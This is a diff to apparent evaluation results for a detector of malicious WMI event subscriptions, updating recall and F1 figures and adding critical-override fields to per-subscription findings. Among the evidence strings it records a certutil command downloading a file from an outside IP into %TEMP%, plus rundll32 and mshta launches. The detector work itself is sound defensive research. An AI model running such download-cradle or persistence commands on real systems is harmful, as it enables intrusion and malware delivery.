@@ -194,19 +194,32 @@
     },
     {
       "threshold": 80,
-      "tp": 19,
+      "tp": 20,
       "fp": 0,
       "tn": 16,
-      "fn": 5,
+      "fn": 4,
       "precision": 1.0,
-      "recall": 0.7917,
-      "f1": 0.8837,
+      "recall": 0.8333,
+      "f1": 0.9091,
       "fpr": 0.0,
-      "accuracy": 0.875,
+      "accuracy": 0.9,
       "support": 40
     },
     {
       "threshold": 85,
+      "tp": 20,
+      "fp": 0,
+      "tn": 16,
+      "fn": 4,
+      "precision": 1.0,
+      "recall": 0.8333,
+      "f1": 0.9091,
+      "fpr": 0.0,
+      "accuracy": 0.9,
+      "support": 40
+    },
+    {
+      "threshold": 90,
       "tp": 19,
       "fp": 0,
       "tn": 16,
@@ -219,42 +232,29 @@
       "support": 40
     },
     {
-      "threshold": 90,
-      "tp": 18,
-      "fp": 0,
-      "tn": 16,
-      "fn": 6,
-      "precision": 1.0,
-      "recall": 0.75,
-      "f1": 0.8571,
-      "fpr": 0.0,
-      "accuracy": 0.85,
-      "support": 40
-    },
-    {
       "threshold": 95,
-      "tp": 14,
+      "tp": 15,
       "fp": 0,
       "tn": 16,
-      "fn": 10,
+      "fn": 9,
       "precision": 1.0,
-      "recall": 0.5833,
-      "f1": 0.7368,
+      "recall": 0.625,
+      "f1": 0.7692,
       "fpr": 0.0,
-      "accuracy": 0.75,
+      "accuracy": 0.775,
       "support": 40
     },
     {
       "threshold": 100,
-      "tp": 12,
+      "tp": 13,
       "fp": 0,
       "tn": 16,
-      "fn": 12,
+      "fn": 11,
       "precision": 1.0,
-      "recall": 0.5,
-      "f1": 0.6667,
+      "recall": 0.5417,
+      "f1": 0.7027,
       "fpr": 0.0,
-      "accuracy": 0.7,
+      "accuracy": 0.725,
       "support": 40
     }
   ],
@@ -337,17 +337,17 @@
       "rules": [
         {
           "rule": "R01",
-          "strict_tp": 19,
-          "strict_fn": 5,
+          "strict_tp": 20,
+          "strict_fn": 4,
           "strict_fp": 0,
-          "strict_recall": 0.7917,
+          "strict_recall": 0.8333,
           "strict_fpr": 0.0,
           "triage_tp": 23,
           "triage_fn": 1,
           "triage_fp": 0,
           "triage_recall": 0.9583,
           "triage_fpr": 0.0,
-          "strict_recall_drop": 0.1666,
+          "strict_recall_drop": 0.125,
           "triage_recall_drop": 0.0417
         },
         {
@@ -1768,7 +1768,7 @@
           "family": "sid_switch",
           "base_scenario": "M11_process_mshta",
           "label": 1,
-          "score": 95,
+          "score": 100,
           "verdict": "malicious",
           "strict_predicted": 1,
           "triage_predicted": 1
@@ -1903,7 +1903,7 @@
           "family": "sid_switch",
           "base_scenario": "M14_process_trace_encoded",
           "label": 1,
-          "score": 80,
+          "score": 100,
           "verdict": "malicious",
           "strict_predicted": 1,
           "triage_predicted": 1
@@ -1921,7 +1921,7 @@
           "family": "telemetry_gap",
           "base_scenario": "M14_process_trace_encoded",
           "label": 1,
-          "score": 94,
+          "score": 100,
           "verdict": "malicious",
           "strict_predicted": 1,
           "triage_predicted": 1
@@ -1984,7 +1984,7 @@
           "family": "sid_switch",
           "base_scenario": "M16_timer_bitsadmin",
           "label": 1,
-          "score": 80,
+          "score": 100,
           "verdict": "malicious",
           "strict_predicted": 1,
           "triage_predicted": 1
@@ -2002,7 +2002,7 @@
           "family": "telemetry_gap",
           "base_scenario": "M16_timer_bitsadmin",
           "label": 1,
-          "score": 94,
+          "score": 100,
           "verdict": "malicious",
           "strict_predicted": 1,
           "triage_predicted": 1
@@ -2200,7 +2200,7 @@
           "family": "rename_neutral",
           "base_scenario": "M21_timer_msiexec",
           "label": 1,
-          "score": 75,
+          "score": 100,
           "verdict": "malicious",
           "strict_predicted": 1,
           "triage_predicted": 1
@@ -2209,16 +2209,16 @@
           "family": "sid_switch",
           "base_scenario": "M21_timer_msiexec",
           "label": 1,
-          "score": 55,
-          "verdict": "suspicious",
-          "strict_predicted": 0,
+          "score": 100,
+          "verdict": "malicious",
+          "strict_predicted": 1,
           "triage_predicted": 1
         },
         {
           "family": "namespace_move",
           "base_scenario": "M21_timer_msiexec",
           "label": 1,
-          "score": 81,
+          "score": 100,
           "verdict": "malicious",
           "strict_predicted": 1,
           "triage_predicted": 1
@@ -2227,7 +2227,7 @@
           "family": "telemetry_gap",
           "base_scenario": "M21_timer_msiexec",
           "label": 1,
-          "score": 69,
+          "score": 100,
           "verdict": "malicious",
           "strict_predicted": 1,
           "triage_predicted": 1
@@ -2403,14 +2403,13 @@
         },
         "sid_switch": {
           "malicious": 24,
-          "strict_recall": 0.875,
+          "strict_recall": 0.9167,
           "triage_recall": 1.0,
           "benign": 16,
           "strict_fpr": 0.0,
           "triage_fpr": 0.8125,
           "strict_failures": [
             "M19_timer_wscript",
-            "M21_timer_msiexec",
             "M23_timer_schtasks"
           ],
           "triage_failures": []
@@ -2556,6 +2555,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Disk Capacity Alert",
             "namespace": "root\\subscription",
@@ -2580,7 +2582,8 @@
               "rule": "R01",
               "title": "Permanent consumer registered",
               "weight": 10,
-              "detail": "SMTPEventConsumer is a permanent consumer and needs an explicit business justification."
+              "detail": "SMTPEventConsumer is a permanent consumer and needs an explicit business justification.",
+              "critical": false
             }
           ]
         }
@@ -2602,6 +2605,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "GPO Refresh Trigger",
             "namespace": "root\\subscription",
@@ -2624,7 +2630,8 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             }
           ]
         }
@@ -2646,6 +2653,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Disk Inventory",
             "namespace": "root\\Inventory",
@@ -2668,19 +2678,22 @@
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R01",
               "title": "Permanent consumer registered",
               "weight": 8,
-              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification."
+              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification.",
+              "critical": false
             },
             {
               "rule": "R11",
               "title": "Non-default WMI namespace",
               "weight": 6,
-              "detail": "filter/consumer stored in root\\Inventory. Custom namespaces hide subscriptions from the usual root\\subscription triage."
+              "detail": "filter/consumer stored in root\\Inventory. Custom namespaces hide subscriptions from the usual root\\subscription triage.",
+              "critical": false
             }
           ]
         }
@@ -2702,6 +2715,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "AV Service Audit",
             "namespace": "root\\subscription",
@@ -2726,19 +2742,22 @@
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R08",
               "title": "High-frequency WQL polling",
               "weight": 6,
-              "detail": "WITHIN 60s is a short polling interval."
+              "detail": "WITHIN 60s is a short polling interval.",
+              "critical": false
             },
             {
               "rule": "R01",
               "title": "Permanent consumer registered",
               "weight": 5,
-              "detail": "NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification."
+              "detail": "NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.",
+              "critical": false
             }
           ]
         }
@@ -2760,6 +2779,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Nightly Backup Job",
             "namespace": "root\\subscription",
@@ -2782,13 +2804,15 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             }
           ]
         }
@@ -2810,6 +2834,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Helpdesk Inventory Trigger",
             "namespace": "root\\subscription",
@@ -2832,13 +2859,15 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             }
           ]
         }
@@ -2860,6 +2889,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Ops Disk Heartbeat",
             "namespace": "root\\OpsMonitoring",
@@ -2882,19 +2914,22 @@
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R01",
               "title": "Permanent consumer registered",
               "weight": 8,
-              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification."
+              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification.",
+              "critical": false
             },
             {
               "rule": "R11",
               "title": "Non-default WMI namespace",
               "weight": 6,
-              "detail": "filter/consumer stored in root\\OpsMonitoring. Custom namespaces hide subscriptions from the usual root\\subscription triage."
+              "detail": "filter/consumer stored in root\\OpsMonitoring. Custom namespaces hide subscriptions from the usual root\\subscription triage.",
+              "critical": false
             }
           ]
         }
@@ -2916,6 +2951,9 @@
           "verdict": "benign",
           "allowlisted": true,
           "matched_allowlist": "builtin-scm-eventlog",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "SCM Event Log Filter",
             "namespace": "root\\subscription",
@@ -2941,7 +2979,8 @@
               "rule": "R00",
               "title": "Matched signed baseline allow-list",
               "weight": 0,
-              "detail": "Object matches known-good entry 'builtin-scm-eventlog'. Exact query, class and namespace were required for the match."
+              "detail": "Object matches known-good entry 'builtin-scm-eventlog'. Exact query, class and namespace were required for the match.",
+              "critical": false
             }
           ]
         }
@@ -2963,6 +3002,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "IT Health Log Filter",
             "namespace": "root\\subscription",
@@ -2986,19 +3028,22 @@
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R01",
               "title": "Permanent consumer registered",
               "weight": 8,
-              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification."
+              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification.",
+              "critical": false
             }
           ]
         }
@@ -3020,6 +3065,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Service State Audit",
             "namespace": "root\\subscription",
@@ -3044,19 +3092,22 @@
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R08",
               "title": "High-frequency WQL polling",
               "weight": 6,
-              "detail": "WITHIN 60s is a short polling interval."
+              "detail": "WITHIN 60s is a short polling interval.",
+              "critical": false
             },
             {
               "rule": "R01",
               "title": "Permanent consumer registered",
               "weight": 5,
-              "detail": "NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification."
+              "detail": "NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.",
+              "critical": false
             }
           ]
         }
@@ -3078,6 +3129,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Nightly Backup Trigger",
             "namespace": "root\\subscription",
@@ -3100,13 +3154,15 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             }
           ]
         }
@@ -3128,6 +3184,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Disk Space Alert",
             "namespace": "root\\subscription",
@@ -3152,7 +3211,8 @@
               "rule": "R01",
               "title": "Permanent consumer registered",
               "weight": 10,
-              "detail": "SMTPEventConsumer is a permanent consumer and needs an explicit business justification."
+              "detail": "SMTPEventConsumer is a permanent consumer and needs an explicit business justification.",
+              "critical": false
             }
           ]
         }
@@ -3174,6 +3234,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Ops Service Probe",
             "namespace": "root\\OpsMonitoring",
@@ -3197,25 +3260,29 @@
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R01",
               "title": "Permanent consumer registered",
               "weight": 8,
-              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification."
+              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification.",
+              "critical": false
             },
             {
               "rule": "R11",
               "title": "Non-default WMI namespace",
               "weight": 6,
-              "detail": "filter/consumer stored in root\\OpsMonitoring. Custom namespaces hide subscriptions from the usual root\\subscription triage."
+              "detail": "filter/consumer stored in root\\OpsMonitoring. Custom namespaces hide subscriptions from the usual root\\subscription triage.",
+              "critical": false
             }
           ]
         }
@@ -3237,6 +3304,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Endpoint Inventory",
             "namespace": "root\\subscription",
@@ -3259,19 +3329,22 @@
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R01",
               "title": "Permanent consumer registered",
               "weight": 8,
-              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification."
+              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification.",
+              "critical": false
             }
           ]
         }
@@ -3293,6 +3366,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Patch Compliance Check",
             "namespace": "root\\subscription",
@@ -3315,7 +3391,8 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             }
           ]
         }
@@ -3337,6 +3414,9 @@
           "verdict": "benign",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Process Audit Filter",
             "namespace": "root\\subscription",
@@ -3359,19 +3439,22 @@
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\ProgramData\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R01",
               "title": "Permanent consumer registered",
               "weight": 8,
-              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification."
+              "detail": "LogFileEventConsumer is a permanent consumer and needs an explicit business justification.",
+              "critical": false
             }
           ]
         }
@@ -3393,6 +3476,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Cache Sync",
             "namespace": "root\\subscription",
@@ -3415,37 +3501,43 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R14",
               "title": "WmiPrvSE spawned a suspicious child process",
               "weight": 20,
-              "detail": "Consumer execution produced: rundll32.exe C:\\Users\\Public\\cache.dll,Run"
+              "detail": "Consumer execution produced: rundll32.exe C:\\Users\\Public\\cache.dll,Run",
+              "critical": false
             },
             {
               "rule": "R04",
               "title": "Command interpreter or LOLBin launch",
               "weight": 15,
-              "detail": "Action starts rundll32.exe, which is typical for scripted execution but uncommon for monitoring consumers."
+              "detail": "Action starts rundll32.exe, which is typical for scripted execution but uncommon for monitoring consumers.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\Users\\Public\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\Users\\Public\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R09",
               "title": "Subscription created by a non-SYSTEM principal",
               "weight": 10,
-              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context."
+              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.",
+              "critical": false
             },
             {
               "rule": "R13",
               "title": "Activation logged under a user account",
               "weight": 10,
-              "detail": "Event 5861 for 'Cache Sync' records user 'NT230LAB\\student' rather than SYSTEM."
+              "detail": "Event 5861 for 'Cache Sync' records user 'NT230LAB\\student' rather than SYSTEM.",
+              "critical": false
             }
           ]
         }
@@ -3467,6 +3559,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": true,
+          "blocked": true,
+          "policy": "critical-override",
           "filter": {
             "name": "Update Helper",
             "namespace": "root\\subscription",
@@ -3489,43 +3584,50 @@
               "rule": "R03",
               "title": "Network retrieval in consumer action",
               "weight": 30,
-              "detail": "Action references remote content (http://); a permanent subscription must not be a download cradle."
+              "detail": "Action references remote content (http://); a permanent subscription must not be a download cradle.",
+              "critical": true
             },
             {
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R04",
               "title": "Command interpreter or LOLBin launch",
               "weight": 15,
-              "detail": "Action starts mshta.exe, which is typical for scripted execution but uncommon for monitoring consumers."
+              "detail": "Action starts mshta.exe, which is typical for scripted execution but uncommon for monitoring consumers.",
+              "critical": false
             },
             {
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R08",
               "title": "High-frequency WQL polling",
               "weight": 10,
-              "detail": "WITHIN 5s causes very high-frequency polling."
+              "detail": "WITHIN 5s causes very high-frequency polling.",
+              "critical": false
             },
             {
               "rule": "R09",
               "title": "Subscription created by a non-SYSTEM principal",
               "weight": 10,
-              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context."
+              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.",
+              "critical": false
             },
             {
               "rule": "R13",
               "title": "Activation logged under a user account",
               "weight": 10,
-              "detail": "Event 5861 for 'Update Helper' records user 'NT230LAB\\student' rather than SYSTEM."
+              "detail": "Event 5861 for 'Update Helper' records user 'NT230LAB\\student' rather than SYSTEM.",
+              "critical": false
             }
           ]
         }
@@ -3547,6 +3649,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": false,
+          "blocked": false,
+          "policy": "",
           "filter": {
             "name": "Service State Sync",
             "namespace": "root\\subscription",
@@ -3570,43 +3675,50 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R06",
               "title": "Scripting host abuse in inline script",
               "weight": 15,
-              "detail": "Inline script uses Scripting.FileSystemObject to create processes or write files, the usual ActiveScriptEventConsumer payload."
+              "detail": "Inline script uses Scripting.FileSystemObject to create processes or write files, the usual ActiveScriptEventConsumer payload.",
+              "critical": false
             },
             {
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references \\Windows\\Temp\\, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references \\Windows\\Temp\\, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R08",
               "title": "High-frequency WQL polling",
               "weight": 10,
-              "detail": "WITHIN 5s causes very high-frequency polling."
+              "detail": "WITHIN 5s causes very high-frequency polling.",
+              "critical": false
             },
             {
               "rule": "R09",
               "title": "Subscription created by a non-SYSTEM principal",
               "weight": 10,
-              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context."
+              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.",
+              "critical": false
             },
             {
               "rule": "R13",
               "title": "Activation logged under a user account",
               "weight": 10,
-              "detail": "Event 5861 for 'Service State Sync' records user 'NT230LAB\\student' rather than SYSTEM."
+              "detail": "Event 5861 for 'Service State Sync' records user 'NT230LAB\\student' rather than SYSTEM.",
+              "critical": false
             }
           ]
         }
@@ -3628,6 +3740,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": true,
+          "blocked": true,
+          "policy": "critical-override",
           "filter": {
             "name": "Cleanup Task",
             "namespace": "root\\subscription",
@@ -3650,55 +3765,64 @@
               "rule": "R03",
               "title": "Network retrieval in consumer action",
               "weight": 30,
-              "detail": "Action references remote content (http://); a permanent subscription must not be a download cradle."
+              "detail": "Action references remote content (http://); a permanent subscription must not be a download cradle.",
+              "critical": true
             },
             {
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R14",
               "title": "WmiPrvSE spawned a suspicious child process",
               "weight": 20,
-              "detail": "Consumer execution produced: certutil.exe -urlcache -f http://198.51.100.23/x %TEMP%\\x"
+              "detail": "Consumer execution produced: certutil.exe -urlcache -f http://198.51.100.23/x %TEMP%\\x",
+              "critical": true
             },
             {
               "rule": "R04",
               "title": "Command interpreter or LOLBin launch",
               "weight": 15,
-              "detail": "Action starts certutil.exe, which is typical for scripted execution but uncommon for monitoring consumers."
+              "detail": "Action starts certutil.exe, which is typical for scripted execution but uncommon for monitoring consumers.",
+              "critical": false
             },
             {
               "rule": "R07",
               "title": "WQL watches a security-sensitive class",
               "weight": 15,
-              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class."
+              "detail": "Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.",
+              "critical": false
             },
             {
               "rule": "R05",
               "title": "User-writable target path",
               "weight": 10,
-              "detail": "Action references %TEMP%, a location writable by non-privileged users (staging/marker location)."
+              "detail": "Action references %TEMP%, a location writable by non-privileged users (staging/marker location).",
+              "critical": false
             },
             {
               "rule": "R09",
               "title": "Subscription created by a non-SYSTEM principal",
               "weight": 10,
-              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context."
+              "detail": "CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.",
+              "critical": false
             },
             {
               "rule": "R13",
               "title": "Activation logged under a user account",
               "weight": 10,
-              "detail": "Event 5861 for 'Cleanup Task' records user 'NT230LAB\\student' rather than SYSTEM."
+              "detail": "Event 5861 for 'Cleanup Task' records user 'NT230LAB\\student' rather than SYSTEM.",
+              "critical": false
             },
             {
               "rule": "R08",
               "title": "High-frequency WQL polling",
               "weight": 6,
-              "detail": "WITHIN 30s is a short polling interval."
+              "detail": "WITHIN 30s is a short polling interval.",
+              "critical": false
             }
           ]
         }
@@ -3720,6 +3844,9 @@
           "verdict": "malicious",
           "allowlisted": false,
           "matched_allowlist": "",
+          "critical": true,
+          "blocked": true,
+          "policy": "critical-override",
           "filter": {
             "name": "Trace Sync",
             "namespace": "root\\subscription",
@@ -3742,37 +3869,43 @@
               "rule": "R01",
               "title": "High-risk permanent consumer class",
               "weight": 25,
-              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type."
+              "detail": "CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.",
+              "critical": false
             },
             {
               "rule": "R02",
               "title": "Encoded or obfuscated action",
               "weight": 25,
-              "detail": "Consumer action contains an encoding/obfuscation primitive (-EncodedCommand, FromBase64String, [char[]] ...)."
+              "detail": "Consumer action contains an encoding/obfuscation primitive (-EncodedCommand, FromBase64String, [char[]] ...).",
+              "critical": true
             },
             {
               "rule": "R04",
               "title": "Command interpreter or LOLBin launch",
               "weight": 15,
-              "detail": "Action starts powershell.exe, which is typical for scripted execution but uncommon for monitoring consumers."
